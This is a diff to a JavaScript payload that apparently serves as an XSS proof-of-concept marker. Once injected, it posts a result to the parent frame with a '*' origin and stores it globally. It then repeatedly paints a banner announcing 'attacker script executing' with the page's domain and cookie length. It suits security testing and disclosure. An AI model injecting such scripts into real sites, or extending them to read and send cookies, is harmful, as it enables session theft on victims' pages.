@@ -10,17 +10,19 @@
   };
   try { parent.postMessage({ zq9g16: r }, "*"); } catch (e) {}
   try { window.__zq9g16 = r; } catch (e) {}
-  function banner() {
+  function paint() {
     try {
-      var d = document.createElement("div");
-      d.id = "zq9g16banner";
+      var d = document.getElementById("zq9g16banner");
+      if (!d) { d = document.createElement("div"); d.id = "zq9g16banner"; }
       d.setAttribute("style",
         "position:fixed;top:0;left:0;right:0;z-index:2147483647;background:#b3005e;color:#fff;" +
-        "font:700 20px/1.35 system-ui;padding:14px;border:4px solid #ff2bb0");
-      d.textContent = "ZQ9 attacker script executing on origin: " + document.domain +
-        "  |  document.cookie length here: " + (document.cookie || "").length;
+        "font:700 19px/1.4 system-ui;padding:16px;border:4px solid #ff2bb0;text-align:left");
+      d.textContent = "ZQ9 attacker script is executing on origin: " + document.domain +
+        "   |   it can read document.cookie here (" + (document.cookie || "").length + " chars)";
       (document.body || document.documentElement).appendChild(d);
     } catch (e) {}
   }
-  if (document.body) banner(); else document.addEventListener("DOMContentLoaded", banner);
+  var n = 0;
+  var t = setInterval(function () { paint(); if (++n > 16) clearInterval(t); }, 500);
+  paint();
 })();
